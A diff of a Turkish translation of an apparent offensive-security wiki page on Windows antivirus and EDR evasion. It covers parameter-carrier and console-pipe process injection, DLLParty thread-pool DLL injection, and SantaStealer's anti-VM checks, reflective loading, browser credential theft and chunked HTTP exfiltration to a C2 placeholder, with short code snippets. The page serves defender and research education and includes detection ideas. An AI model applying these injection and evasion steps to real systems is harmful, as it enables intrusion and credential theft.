-2. `NtProtectVirtualMemory` / `VirtualProtectEx` ile seçilen parametre sayfasını yürütülebilir hâle getirin
+1. Süreci normal şekilde oluşturun (askıya alınmış olarak değil)
+2. Seçilen parametre sayfasını `NtProtectVirtualMemory` / `VirtualProtectEx` ile yürütülebilir hâle getirin
 3. `PROCESS_INFORMATION` içinde zaten döndürülen ana iş parçacığı tanıtıcısını yeniden kullanın
-4. `NtSetContextThread` (`CONTEXT_CONTROL`, `RIP`’i üzerine yazın) ile yürütmeyi yönlendirin
+4. `NtSetContextThread` ile yürütmeyi yönlendirin (`CONTEXT_CONTROL`, `RIP`’yi üzerine yazın)
 
-Klasik thread hijacking iş akışlarından farklı olarak, bu işlem `SuspendThread` / `ResumeThread` gerektirmez; döndürülen ana iş parçacığı tanıtıcısının bağlamı doğrudan değiştirilebilir.
+Klasik iş parçacığı ele geçirme iş akışlarından farklı olarak bu yöntem **gerektirmez** `SuspendThread` / `ResumeThread`; döndürülen ana iş parçacığı tanıtıcısının bağlamı doğrudan değiştirilebilir.
 
-Bu yaklaşım, enjeksiyon için yaygın olarak izlenen çeşitli API’leri kullanmaktan kaçınır:
+Bu, ekleme işlemleri için yaygın olarak izlenen çeşitli API’lerden kaçınmayı sağlar:
 
 - `VirtualAllocEx` / `NtAllocateVirtualMemory(Ex)`
 - `WriteProcessMemory` / `NtWriteVirtualMemory`
 - `CreateRemoteThread` / `NtCreateThreadEx`
-- çoğu zaman `SuspendThread` / `ResumeThread` de
+- çoğunlukla `SuspendThread` / `ResumeThread` de kullanılır
 
-### Null bayt sınırlaması ve aşamalı shellcode
+### <span class="translation-source-anchor" id="null-bayt-sınırlaması-ve-aşamalı-shellcode"></span><span class="translation-source-anchor" id="null-byte-limitation-and-staged-shellcode"></span>Null bayt sınırlaması ve aşamalı kabuk kodu
 
-Üç taşıyıcının da verisi **dize veya dize benzeri** olduğundan, `0x00` içeren ham bir payload aktarım sırasında kesilir. Pratik bir çözüm, sabit değerleri çalışma zamanında yeniden oluşturan ve ardından rastgele bir ikinci aşamayı yükleyen **null içermeyen bir ilk aşama** kullanmaktır.
+Üç taşıyıcının tamamı **dize veya dize benzeri veriler** olduğundan, `0x00` içeren ham bir yük aktarım sırasında kesilir. Uygulanabilir bir çözüm, sabitleri çalışma zamanında yeniden oluşturan ve ardından istenen ikinci aşamayı yükleyen **null içermeyen bir ilk aşama** kullanmaktır.
 
-Basit bir yöntem, XOR tabanlı sabit değer sentezidir:
+Basit bir yöntem, XOR tabanlı sabit sentezidir:
 
 ```asm
 mov rax, XOR_A
@@ -1456,82 +1456,82 @@ mov r15, XOR_B
 xor rax, r15 ; result = desired value, without embedding 0x00 bytes
 ```
 
-Bu, ilk aşamanın taşınan parametreye null byte eklemeden stack string'leri, API argümanlarını, DLL yollarını veya ikinci aşama shellcode loader'ı oluşturmasını sağlar.
+Bu yöntem, ilk aşamanın aktarılan parametreye null bayt yerleştirmeden yığın dizeleri, API bağımsız değişkenleri, DLL yolları veya ikinci aşama kabuk kodu yükleyicisi oluşturmasını sağlar.
 
-### İlk aşamadan stack tabanlı API çağrıları
+### <span class="translation-source-anchor" id="ilk-aşamadan-stack-tabanlı-api-çağrıları"></span><span class="translation-source-anchor" id="stack-based-api-calls-from-the-first-stage"></span>İlk aşamadan yığın tabanlı API çağrıları
 
 İlk aşamanın `LoadLibraryA` gibi API'leri çağırması gerekiyorsa şunları yapabilir:
 
-- string/buffer'ı hedef stack'ine push etmek
-- **32-byte x64 shadow space** ayırmak
-- `RCX`, `RDX`, `R8`, `R9` değerlerini sabitlere veya `RSP`'ye göreli pointer'lara ayarlamak
-- çağrıdan önce `RSP`'yi **16-byte hizalı** tutmak
+- dizeyi/arabelleği hedef yığının üzerine itmek
+- **32 baytlık x64 gölge alanını** ayırmak
+- `RCX`, `RDX`, `R8`, `R9` kayıtlarını sabit değerlere veya `RSP`'ye göreli işaretçilere ayarlamak
+- çağrıdan önce `RSP`'yi **16 bayt hizalı** tutmak
 
-İkinci aşama daha sonra stack'ten bir `PAGE_READWRITE` tahsisine kopyalanabilir, `VirtualProtect` ile `PAGE_EXECUTE_READ` olarak değiştirilebilir ve doğrudan RWX tahsisinden kaçınmak için çalıştırılabilir.
+Ardından ikinci aşama yığından `PAGE_READWRITE` tahsisine kopyalanabilir, `VirtualProtect` ile `PAGE_EXECUTE_READ` olarak değiştirilebilir ve doğrudan RWX tahsisinden kaçınarak bu konuma atlanabilir.
 
-### Tespit fikirleri
+### <span class="translation-source-anchor" id="detection-ideas"></span>Tespit fikirleri
 
 Yazarların belirttiği iyi avlanma fırsatları:
 
-- **process-parameter sayfalarını executable** yapan `VirtualProtectEx` / `NtProtectVirtualMemory`
-- bu koruma değişikliğini takip eden `SetThreadContext` / `NtSetContextThread`
-- `PEB` ve ardından `RTL_USER_PROCESS_PARAMETERS` üzerinde uzak okuma işlemleri
-- süreç oluşturma sırasında alışılmadık derecede uzun / yüksek entropili `lpCommandLine`, `lpEnvironment` veya `STARTUPINFO.lpReserved` değerleri
+- `VirtualProtectEx` / `NtProtectVirtualMemory` ile **süreç parametre sayfalarının yürütülebilir hâle getirilmesi**
+- bu koruma değişikliğinin ardından `SetThreadContext` / `NtSetContextThread` kullanılması
+- `PEB`'nin, ardından `RTL_USER_PROCESS_PARAMETERS`'ın uzaktan okunması
+- süreç oluşturulurken olağan dışı uzunlukta / yüksek entropili `lpCommandLine`, `lpEnvironment` veya `STARTUPINFO.lpReserved` değerleri
 
-### Notlar
+### <span class="translation-source-anchor" id="notes"></span>Notlar
 
-- P3, **süreçler arası bir aktarım tekniğidir**; tek başına tam bir execution primitive değildir: kopyalanan parametre hâlâ execute izni değişikliği ve bir execution redirection yöntemi gerektirir.
-- `RtlCreateProcessReflection` / Dirty Vanity yazarlar tarafından değerlendirildi, ancak dahili olarak `NtWriteVirtualMemory` ve `NtCreateThreadEx` gibi şüpheli primitive'lere başvurduğu için reddedildi.
+- P3, başlı başına tam bir yürütme yöntemi değil, **süreçler arası aktarım hilesidir**: kopyalanan parametrenin yine de yürütme izni değişikliğine ve yürütmeyi başka yöne yönlendirme yöntemine ihtiyacı vardır.
+- Yazarlar `RtlCreateProcessReflection` / Dirty Vanity'yi değerlendirmiş ancak `NtWriteVirtualMemory` ve `NtCreateThreadEx` gibi şüpheli ilkel işlemlere dahilen ulaştığı için reddetmiştir.
 
-Thread description'lar aracılığıyla **mevcut** bir Windows sürecine payload aktarımı ve ardından waiting-thread return-address hijacking için bkz. [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+İş parçacığı açıklamaları üzerinden **mevcut** bir Windows sürecine yük taşınması ve ardından bekleyen iş parçacığının dönüş adresinin ele geçirilmesi için bkz. [İş Parçacığı Adlandırma ve Bekleyen İş Parçacığını Ele Geçirme](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
 
-## Console STDIN pipe injection
+## <span class="translation-source-anchor" id="console-stdin-pipe-injection"></span>Konsol STDIN kanalı enjeksiyonu
 
-Etkileşimli bir console child, **payload aktarım primitive'i** olarak da kullanılabilir. Injector, child'ın standard input'unu bir pipe'a yönlendirir ve bir marker'ın ardından shellcode gönderir. Console programı veriyi kendi özel belleğine okuduktan sonra injector bu buffer'ı bulur, executable yapar ve bir child thread'ini bu adrese yönlendirir. Bu yöntem `VirtualAllocEx` ve `WriteProcessMemory` kullanımını önler; ancak yine de genel bir EDR bypass değil, process injection'dır.<sup>[[41]](#references)</sup>
+Etkileşimli bir konsol alt süreci, **yük aktarımı yöntemi** olarak da kullanılabilir. Enjektör, alt sürecin standart girişini bir kanala yönlendirir ve bir işaretleyicinin ardından kabuk kodunu gönderir. Konsol programı verileri kendi özel belleğine okuduktan sonra enjektör bu arabelleği bulur, yürütülebilir hâle getirir ve bir alt süreç iş parçacığını buraya yönlendirir. Bu yöntem `VirtualAllocEx` ve `WriteProcessMemory` kullanımını önler; ancak genel amaçlı bir EDR atlatma yöntemi değil, yine de süreç enjeksiyonudur.<sup>[[41]](#references)</sup>
 
-"named-pipe" açıklamasına rağmen referans uygulaması, **anonymous pipe** oluşturan `CreatePipe` işlevini çağırır. Windows, anonymous pipe'ları dahili olarak benzersiz adlı pipe nesneleriyle uygular; ancak PoC ne bir `\\.\pipe\<name>` yolu seçer ne de `CreateNamedPipe` çağırır. Varsayılan güvenlik tanımlayıcısıyla devralınabilir handle'lar oluşturur, okuma handle'ını `STARTUPINFO.hStdInput` içine yerleştirir, `STARTF_USESTDHANDLES` ayarlar ve handle inheritance etkinleştirilmiş şekilde yeni bir child başlatır. Dolayısıyla bu PoC, sağlanan console executable'ını başlatır; pipe'ını mevcut bir sürece bağlamaz.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
+"Adlandırılmış kanal" olarak tanımlanmasına rağmen referans uygulama, bir **anonim kanal** oluşturan `CreatePipe` işlevini çağırır. Windows, anonim kanalları dahili olarak benzersiz adlara sahip kanal nesneleriyle uygular; ancak PoC ne bir `\\.\pipe\<name>` yol seçer ne de `CreateNamedPipe` çağrısı yapar. Varsayılan güvenlik tanımlayıcısıyla devralınabilir tanıtıcılar oluşturur, okuma tanıtıcısını `STARTUPINFO.hStdInput` içine yerleştirir, `STARTF_USESTDHANDLES` ayarını yapar ve tanıtıcı devralma etkin olarak yeni bir alt süreç başlatır. Bu nedenle bu PoC, sağlanan konsol yürütülebilir dosyasını başlatır; boru hattını mevcut bir sürece bağlamaz.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
 
-### Referans iş akışı
+### <span class="translation-source-anchor" id="referans-iş-akışı"></span><span class="translation-source-anchor" id="reference-workflow"></span>Örnek iş akışı
 
-Uygulama aşağıdaki zinciri kullanır:<sup>[[41]](#references)</sup>
+Uygulama şu adımları izler:<sup>[[41]](#references)</sup>
 
-1. Child'ın `STDIN` ve `STDOUT`'u için anonymous pipe çiftleri oluşturur. Parent tarafındaki iki handle'da inheritance özelliğini kapatır ve süreç oluşturulduktan sonra parent'taki child tarafı kopyalarını kapatır.
-2. `CREATE_NEW_CONSOLE` ile `netsh.exe` veya `nslookup.exe` gibi etkileşimli bir executable başlatır. Child, yönlendirilmiş standart handle'ları devralır.
-3. Tam ikili `rawData` dizisini parent tarafındaki `STDIN` handle'ı üzerinden `WriteFile` ile gönderir. Console programı byte'ları tüketir ve bir kopyasını kendi özel committed bölgelerinden birinde bırakır.
-4. Child'ın adres alanını `VirtualQueryEx` ile tarar, olası `MEM_PRIVATE` bölgelerini `ReadProcessMemory` ile okur ve `rawData`'nın başındaki marker'ı arar.
-5. Bulunan buffer'ın korumasını `VirtualProtectEx` ile `PAGE_EXECUTE_READWRITE` olarak değiştirir.
-6. Ana thread'i belirler, askıya alır, `NtSetContextThread` ile `RIP`'yi `found_address + 0x19` olarak ayarlar ve thread'i devam ettirir.
+1. Alt sürecin `STDIN` ve `STDOUT` akışları için anonim boru çiftleri oluşturun. Üst sürece ait iki tanıtıcıda kalıtımı kapatın ve işlem oluşturulduktan sonra alt sürece ait kopyaları üst süreçte kapatın.
+2. `netsh.exe` veya `nslookup.exe` gibi etkileşimli bir yürütülebilir dosyayı `CREATE_NEW_CONSOLE` ile başlatın. Alt süreç, yönlendirilmiş standart tanıtıcıları devralır.
+3. `WriteFile` ile üst sürece ait `STDIN` tanıtıcısı üzerinden `rawData` ikili dizisinin tamamını gönderin. Konsol programı baytları tüketir ve bunların bir kopyasını özel, ayrılmış bölgelerinden birinde bırakır.
+4. Alt sürecin adres alanını `VirtualQueryEx` ile tarayın, aday `MEM_PRIVATE` bölgelerini `ReadProcessMemory` ile okuyun ve `rawData` dizisinin başındaki işaretçiyi arayın.
+5. Bulunan arabelleğin korumasını `VirtualProtectEx` ile `PAGE_EXECUTE_READWRITE` olarak değiştirin.
+6. Ana iş parçacığını belirleyip askıya alın, `NtSetContextThread` ile `RIP` değerini `found_address + 0x19` olarak ayarlayın ve iş parçacığını devam ettirin.
 
 ```powershell
 InjectSetConsole.exe C:\Windows\System32\netsh.exe
 ```
 
-Sağlanan uygulama x64'e özeldir: `CONTEXT.Rip` değerini değiştirir ve içine gömülü payload x64 shellcode'dur. `rawData`, 25 baytlık bir işaretçiyle başlar; bu nedenle çalıştırılabilir baytlar onaltılık `0x19` offset'inde başlar. Payload'ı değiştirirken bu düzeni koruyun veya işaretçiyi, arama vektörünü, dizi boyutunu ve yürütme offset'ini birlikte güncelleyin. Kaynak yorumlarında ayrıca `0x0A`, `0x0D` ve `0x1A` bad character olarak listelenir. Bu iş akışı çocuğun token'ını veya ayrıcalıklarını değiştirmez.<sup>[[41]](#references)</sup>
+Sağlanan uygulama x64'e özeldir: `CONTEXT.Rip` değerini değiştirir ve gömülü yükü x64 kabuk kodudur. `rawData`, 25 baytlık bir işaretçiyle başlar; dolayısıyla yürütülebilir baytlar onaltılık `0x19` konumundan başlar. Yükü değiştirirken bu düzeni koruyun veya işaretçiyi, arama vektörünü, dizi boyutunu ve yürütme konumunu birlikte güncelleyin. Kaynak kodundaki yorumlarda `0x0A`, `0x0D` ve `0x1A` karakterleri de sorunlu karakterler olarak listeleniyor. Bu iş akışı, alt sürecin belirtecini veya ayrıcalıklarını değiştirmez.<sup>[[41]](#references)</sup>
 
-Küçük native yardımcılar ve payload derleme kalıpları için bkz. [Windows C Payloads](windows-local-privilege-escalation/windows-c-payloads.md).
+Küçük yerel yardımcı programlar ve yük derleme örüntüleri için [Windows C Payloads](windows-local-privilege-escalation/windows-c-payloads.md) sayfasına bakın.
 
-## Shellcode kullanmadan thread-pool callback DLL injection (DLLParty)
+## <span class="translation-source-anchor" id="shellcode-kullanmadan-thread-pool-callback-dll-injection-dllparty"></span><span class="translation-source-anchor" id="thread-pool-callback-dll-injection-without-shellcode-dllparty"></span>Kabuk kodu kullanmadan iş parçacığı havuzu geri çağırım DLL enjeksiyonu (DLLParty)
 
-DLLParty, PoolParty tarzı thread-pool injection yöntemini uyarlayarak mevcut bir hedef worker'ın enjekte edilmiş bir callback stub'ını yürütmesi yerine `LoadLibraryA` çağırmasını sağlar. Dispatch primitive'i, hedef pool'un I/O completion port'una kuyruğa alınan bir `TP_DIRECT` completion'dır. Bu yöntem process permissions'ı atlatmaz: PoC, `OpenProcess(PROCESS_ALL_ACCESS)` çağırır ve okunabilir/yazılabilir hedef belleğe, ayrıca çoğaltılabilir worker-factory ve completion-port handle'larına ihtiyaç duyar.<sup>[[46]](#references)[[47]](#references)</sup>
+DLLParty, enjekte edilmiş bir geri çağırım saplamasını yürütmek yerine mevcut bir hedef çalışan iş parçacığının `LoadLibraryA` çağırmasını sağlayacak şekilde PoolParty tarzı iş parçacığı havuzu enjeksiyonunu uyarlar. Dağıtım ilkeli, hedef havuzun G/Ç tamamlama bağlantı noktasına kuyruğa alınan bir `TP_DIRECT` tamamlamasıdır. Bu yöntem süreç izinlerini aşmaz: PoC, `OpenProcess(PROCESS_ALL_ACCESS)` çağrısını yapar ve hedef belleğin okunabilir/yazılabilir olmasını, ayrıca çalışan fabrikası ve tamamlama bağlantı noktası tanıtıcılarının çoğaltılabilir olmasını gerektirir.<sup>[[46]](#references)[[47]](#references)</sup>
 
-Windows x64'te worker, stack-backed `TP_CALLBACK_INSTANCE` işaretçisini ilk callback argümanı olan `RCX` üzerinden geçirir. `LoadLibraryA` aynı işaretçiyi `LPCSTR` olarak yorumlar. Test edilen yolda `TppWorkerThread`, işaretçiyi `RSP+0x178` konumunda oluştururken bu nesneye yaptığı ilk olağan yazma işlemi `RSP+0x1d0` konumundadır. Bu nedenle, 0x58 baytlık öne sığan null-terminated bir DLL path, dispatch öncesinde üzerine yazılmadan instance'ın başlangıcında yer alabilir. Bu, belirli bir build'de gözlemlenmiştir; belgelenmiş bir Windows ABI garantisi değildir.<sup>[[46]](#references)[[47]](#references)</sup>
+Windows x64'te çalışan, yığındaki `TP_CALLBACK_INSTANCE` nesnesine bir işaretçiyi ilk geri çağırım bağımsız değişkeni olan `RCX` içinde iletir. `LoadLibraryA` aynı işaretçiyi bir `LPCSTR` olarak yorumlar. Test edilen yolda `TppWorkerThread`, işaretçiyi `RSP+0x178` konumunda oluştururken bu nesneye yaptığı ilk olağan yazma işlemini `RSP+0x1d0` konumunda gerçekleştirir. Bu nedenle, 0x58 baytlık bu öneke sığan, null ile sonlandırılmış bir DLL yolu, dağıtım öncesinde üzerine yazılmadan örneğin başlangıcında yer alabilir. Bu, belirli bir derlemeye ilişkin bir gözlemdir; belgelenmiş bir Windows ABI garantisi değildir.<sup>[[46]](#references)[[47]](#references)</sup>
 
-Referans iş akışı şöyledir:<sup>[[46]](#references)[[47]](#references)</sup>
+Örnek iş akışı şöyledir:<sup>[[46]](#references)[[47]](#references)</sup>
 
-1. `NtQuerySystemInformation(SystemHandleInformation)` ile hedefin handle'larını listeleyin ve nesne türlerini sorgulayarak `TpWorkerFactory`'yi belirleyin. Bir worker-factory handle'ını çoğaltın ve `WorkerFactoryBasicInformation`'ı sorgulayın; `StartParameter`, uzak `TP_POOL` değerini verir. `TotalWorkerCount == 0` olan factory'leri atlayın.
-2. `TP_POOL.CompletionPort` değerini okuyun ve pool'un private worker listesini dolaşın. Test edilen Windows 10 19045 x64 build'inde (`ntdll.dll 10.0.19041.4842`), listenin başı `pool+0x60` konumundadır; her bağlantı `worker+0x10` konumundadır, dolayısıyla `worker+0x38` konumundaki callback-instance slot'u `link+0x28` değerine eşittir. PoC; işaretçi hizalamasını, bağlantıların karşılıklılığını, pool sahipliğini, sıfır olmayan thread ID'lerini, yinelenen düğümleri ve sabit bir liste başını denetler.
-3. Kuyruğa alınan completion herhangi bir worker tarafından tüketilebileceğinden, DLL path'ini bulunan **tüm** worker slot'larına yazın. `Callback = LoadLibraryA` olan bir `TP_DIRECT` nesnesini hedef belleğin yazılabilir bir bölgesine yerleştirin. PoC, `VirtualAllocEx` yerine worker stack'inde `last_slot-0x500` konumunu kullanır; bu offset deneyseldir ve etkin stack verileriyle çakışmamalıdır.
-4. Hedef completion-port handle'ını çoğaltın ve `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)` çağrısını yapın. Uzak `TP_DIRECT` adresi completion key'dir. Mevcut bir worker, üzerine yazılmış callback-instance işaretçisiyle `LoadLibraryA` çağırır ve hedefin erişebildiği bir DLL'i yükler.
+1. Hedefin tanıtıcılarını `NtQuerySystemInformation(SystemHandleInformation)` ile numaralandırın ve nesne türlerini sorgulayarak `TpWorkerFactory` tanıtıcılarını belirleyin. Bir çalışan fabrikası tanıtıcısını çoğaltıp `WorkerFactoryBasicInformation` bilgilerini sorgulayın; `StartParameter`, uzak `TP_POOL` nesnesini verir. `TotalWorkerCount == 0` olan fabrikaları atlayın.
+2. Oku `TP_POOL.CompletionPort` ve havuzun özel çalışan listesini dolaş. Test edilen Windows 10 19045 x64 derlemesinde (`ntdll.dll 10.0.19041.4842`), listenin başı `pool+0x60` konumundadır; her bağlantı `worker+0x10` konumundadır, bu nedenle geri çağırma örneği yuvası `worker+0x38`, `link+0x28` değerine eşittir. PoC; işaretçi hizalamasını, bağlantıların karşılıklılığını, havuz sahipliğini, sıfır olmayan iş parçacığı kimliklerini, yinelenen düğümleri ve kararlı bir liste başlığını denetler.
+3. Sıraya alınmış tamamlama herhangi bir çalışan tarafından tüketilebileceğinden, DLL yolunu kurtarılan **her** çalışan yuvasına yaz. Yazılabilir hedef belleğine `TP_DIRECT` yapısını yerleştir ve `Callback = LoadLibraryA` olarak ayarla. PoC, `VirtualAllocEx` yerine çalışan yığınında `last_slot-0x500` konumunu kullanır; bu uzaklık deneysel niteliktedir ve etkin yığın verileriyle çakışmamalıdır.
+4. Hedefin tamamlama bağlantı noktası tanıtıcısını çoğalt ve `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)` çağrısını yap. Uzak `TP_DIRECT` adresi tamamlama anahtarıdır. Mevcut bir çalışan, üzerine yazılmış geri çağırma örneği işaretçisiyle `LoadLibraryA` çağrısını yaparak hedefin zaten erişebildiği bir DLL'yi yükler.
 
-PoC bir hedef PID alır (`DLLParty.exe <target_pid>`) ve `DLLParty.cpp` içinde hard-coded bir DLL path kullanır; x64 executable derlemeden önce hedefin erişebileceği bir path ayarlayın. Ayrıca kendi process'indeki `LoadLibraryA` adresini uzak callback olarak kullanır; dolayısıyla bu adresin hedefte geçerli olduğunu varsayar. Kod, path uzunluğunu 0x58 baytlık önekle karşılaştırmaz veya son öğeyi indekslemeden önce worker dolaşımının bir slot bulup bulmadığını denetlemez. Hedef build için private offset'leri, stack düzenini ve yazılabilir alanı yeniden doğrulayın. `CreateRemoteThreadEx`, shellcode ve `VirtualAllocEx` kullanmamak, process'ler arası yazma işlemlerini veya DLL yükleme telemetrisini ortadan kaldırmaz.<sup>[[46]](#references)[[47]](#references)</sup>
+PoC bir hedef PID (`DLLParty.exe <target_pid>`) alır ve `DLLParty.cpp` içinde sabit kodlanmış bir DLL yolu kullanır; x64 yürütülebilir dosyasını derlemeden önce hedefin erişebileceği bir yol belirle. Ayrıca uzak geri çağırma olarak kendi işleminin `LoadLibraryA` adresini kullanır; bu nedenle bu adresin hedefte de geçerli olduğunu varsayar. Kod, yol uzunluğunu 0x58 baytlık öneke göre denetlemez ve çalışan dolaşımının son öğeyi indislemeden önce bir yuva bulup bulmadığını kontrol etmez. Hedef derleme için özel ofsetleri, yığın düzenini ve yazılabilir alanı yeniden doğrula. `CreateRemoteThreadEx`, kabuk kodu ve `VirtualAllocEx` kullanılmaması, işlemler arası yazma işlemlerini veya DLL yükleme telemetrisini ortadan kaldırmaz.<sup>[[46]](#references)[[47]](#references)</sup>
 
-## Fileless Evasion ve Credential Theft için SantaStealer Tradecraft'ı
+## <span class="translation-source-anchor" id="fileless-evasion-ve-credential-theft-için-santastealer-tradecraftı"></span><span class="translation-source-anchor" id="santastealer-tradecraft-for-fileless-evasion-and-credential-theft"></span>Dosyasız Kaçınma ve Kimlik Bilgisi Hırsızlığı için SantaStealer Taktikleri
 
-SantaStealer (diğer adıyla BluelineStealer), modern info-stealer'ların AV bypass, anti-analysis ve credential access yöntemlerini tek bir iş akışında nasıl bir araya getirdiğini gösterir.<sup>[[24]](#references)</sup>
+SantaStealer (BluelineStealer olarak da bilinir), modern bilgi hırsızlarının AV atlatmayı, analiz karşıtı yöntemleri ve kimlik bilgilerine erişimi tek bir iş akışında nasıl birleştirdiğini gösterir.<sup>[[24]](#references)</sup>
 
-### Keyboard layout gating ve sandbox delay
+### <span class="translation-source-anchor" id="keyboard-layout-gating-ve-sandbox-delay"></span><span class="translation-source-anchor" id="keyboard-layout-gating--sandbox-delay"></span>Klavye düzenine göre filtreleme ve sanal alanda gecikme
 
-- Bir config flag'i (`anti_cis`), `GetKeyboardLayoutList` üzerinden yüklü keyboard layout'ları listeler. Cyrillic layout bulunursa örnek boş bir `CIS` işaretçisi bırakır ve stealer'ları çalıştırmadan sonlanır; böylece hariç tutulan locale'lerde çalışmasını önlerken avcılık için bir iz bırakır.
+- Bir yapılandırma bayrağı (`anti_cis`), yüklü klavye düzenlerini `GetKeyboardLayoutList` aracılığıyla listeler. Kiril alfabesi kullanan bir düzen bulunursa örnek, boş bir `CIS` işaretçisi bırakır ve hırsızlık modüllerini çalıştırmadan önce sonlanır; böylece hariç tutulan bölgelerde hiçbir zaman etkinleşmezken tehdit avcılığı için bir iz bırakır.
 
 ```c
 HKL layouts[64];
@@ -1546,81 +1546,81 @@ for (int i = 0; i < count; i++) {
 Sleep(exec_delay_seconds * 1000); // config-controlled delay to outlive sandboxes
 ```
 
-### Katmanlı `check_antivm` mantığı
+### <span class="translation-source-anchor" id="layered-check_antivm-logic"></span>Katmanlı `check_antivm` mantığı
 
-- A varyantı süreç listesini tarar, her adı özel bir rolling checksum ile hash’ler ve sonucu debugger/sandbox araçları için gömülü blocklist’lerle karşılaştırır; aynı checksum işlemini bilgisayar adı üzerinde tekrarlar ve `C:\analysis` gibi çalışma dizinlerini kontrol eder.
-- B varyantı sistem özelliklerini inceler (minimum süreç sayısı, yakın zamandaki çalışma süresi), VirtualBox additions’ı tespit etmek için `OpenServiceA("VBoxGuest")` çağırır ve single-stepping’i saptamak için uyku sürelerinin çevresinde zamanlama kontrolleri yapar. Herhangi bir eşleşme modüller başlatılmadan önce işlemi durdurur.
+- A varyantı işlem listesini dolaşır, her adı özel bir döngüsel sağlama toplamıyla özetler ve sonucu hata ayıklayıcılar/sanal alanlar için gömülü engelleme listeleriyle karşılaştırır; bilgisayar adı üzerinde de sağlama toplamını yineler ve `C:\analysis` gibi çalışma dizinlerini denetler.
+- B varyantı sistem özelliklerini (asgari işlem sayısı, yakın zamandaki çalışma süresi) inceler, VirtualBox eklentilerini saptamak için `OpenServiceA("VBoxGuest")` çağrısını yapar ve tek adımlı yürütmeyi fark etmek amacıyla uyku aralıklarının çevresinde zamanlama denetimleri gerçekleştirir. Herhangi bir eşleşme, modüller başlatılmadan önce işlemi durdurur.
 
-### Fileless yardımcı + çift ChaCha20 reflective loading
+### <span class="translation-source-anchor" id="fileless-yardımcı--çift-chacha20-reflective-loading"></span><span class="translation-source-anchor" id="fileless-helper--double-chacha20-reflective-loading"></span>Dosyasız yardımcı modül + çift ChaCha20 yansıtmalı yükleme
 
-- Birincil DLL/EXE, diske bırakılan veya belleğe manuel olarak eşlenen bir Chromium kimlik bilgisi yardımcı programı içerir; fileless modda yardımcı program, hiçbir yardımcı dosya oluşturmamak için import ve relocation işlemlerini kendisi çözümler.
-- Bu yardımcı program, ikinci aşama bir DLL’i ChaCha20 ile iki kez şifrelenmiş olarak saklar (iki adet 32 baytlık anahtar + 12 baytlık nonce). Her iki şifre çözme geçişinden sonra blob’u reflective olarak yükler (`LoadLibrary` kullanmadan) ve [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption) üzerinden türetilen `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup` export’larını çağırır.<sup>[[25]](#references)</sup>
-- ChromElevator rutinleri, canlı bir Chromium tarayıcısına inject etmek, AppBound Encryption anahtarlarını devralmak ve ABE güçlendirmesine rağmen SQLite veritabanlarından parolaları/çerezleri/kredi kartlarını doğrudan decrypt etmek için direct-syscall reflective process hollowing kullanır.
+- Birincil DLL/EXE, diske bırakılan veya belleğe elle eşlenen bir Chromium kimlik bilgisi yardımcı modülü içerir; dosyasız mod, içe aktarımları/yeniden konumlandırmaları kendi başına çözümler, bu nedenle yardımcı modüle ait hiçbir dosya izi yazılmaz.
+- Bu yardımcı modül, ikinci aşama DLL'sini ChaCha20 ile iki kez şifrelenmiş olarak saklar (iki adet 32 baytlık anahtar + 12 baytlık nonce). Her iki şifre çözme geçişinin ardından, ikili veriyi yansıtmalı olarak yükler (`LoadLibrary` olmadan) ve [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)'dan türetilmiş `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup` dışa aktarma işlevlerini çağırır.<sup>[[25]](#references)</sup>
+- ChromElevator yordamları, canlı bir Chromium tarayıcısına kod enjekte etmek için doğrudan sistem çağrılarıyla yansıtmalı işlem boşaltma yöntemini kullanır, AppBound Encryption anahtarlarını devralır ve ABE güçlendirmesine rağmen SQLite veritabanlarından parolaları/çerezleri/kredi kartı bilgilerini doğrudan çözer.
 
 
-### Modüler bellek içi toplama ve parçalı HTTP exfil
+### <span class="translation-source-anchor" id="modüler-bellek-içi-toplama-ve-parçalı-http-exfil"></span><span class="translation-source-anchor" id="modular-in-memory-collection--chunked-http-exfil"></span>Modüler bellek içi koleksiyon ve parçalı HTTP ile dışarı sızdırma
 
-- `create_memory_based_log`, genel bir `memory_generators` function-pointer tablosunu dolaşır ve etkinleştirilmiş her modül için (Telegram, Discord, Steam, ekran görüntüleri, belgeler, tarayıcı uzantıları vb.) bir thread başlatır. Her thread sonuçları paylaşılan buffer’lara yazar ve yaklaşık 45 saniyelik join süresinin ardından dosya sayısını bildirir.
-- İşlem tamamlandığında her şey, statik olarak bağlanmış `miniz` kütüphanesiyle `%TEMP%\\Log.zip` olarak zip’lenir. Ardından `ThreadPayload1` 15 saniye uyur ve arşivi HTTP POST ile `http://<C2>:6767/upload` adresine 10 MB’lık parçalar halinde gönderir; tarayıcıya ait bir `multipart/form-data` boundary (`----WebKitFormBoundary***`) taklidi yapar. Her parçaya `User-Agent: upload`, `auth: <build_id>`, isteğe bağlı `w: <campaign_tag>` eklenir; son parçaya ise C2’nin birleştirme işleminin tamamlandığını bilmesi için `complete: true` eklenir.
+- `create_memory_based_log`, genel `memory_generators` işlev işaretçisi tablosunda dolaşır ve etkinleştirilmiş her modül için (Telegram, Discord, Steam, ekran görüntüleri, belgeler, tarayıcı uzantıları vb.) bir iş parçacığı başlatır. Her iş parçacığı sonuçları paylaşılan arabellek yazıp yaklaşık 45 saniyelik birleştirme süresinin ardından dosya sayısını bildirir.
+- İşlem tamamlanınca her şey statik olarak bağlanmış `miniz` kitaplığıyla `%TEMP%\\Log.zip` olarak sıkıştırılır. Ardından `ThreadPayload1`, 15 saniye bekler ve arşivi 10 MB'lık parçalar hâlinde HTTP POST ile `http://<C2>:6767/upload` adresine gönderir; tarayıcıya ait bir `multipart/form-data` sınırını (`----WebKitFormBoundary***`) taklit eder. Her parçaya `User-Agent: upload`, `auth: <build_id>`, isteğe bağlı `w: <campaign_tag>` eklenir; son parçaya ise C2'nin yeniden birleştirmenin tamamlandığını anlaması için `complete: true` eklenir.
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Gelişmiş Evasion Tradecraft: Hassas Module Stomping](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
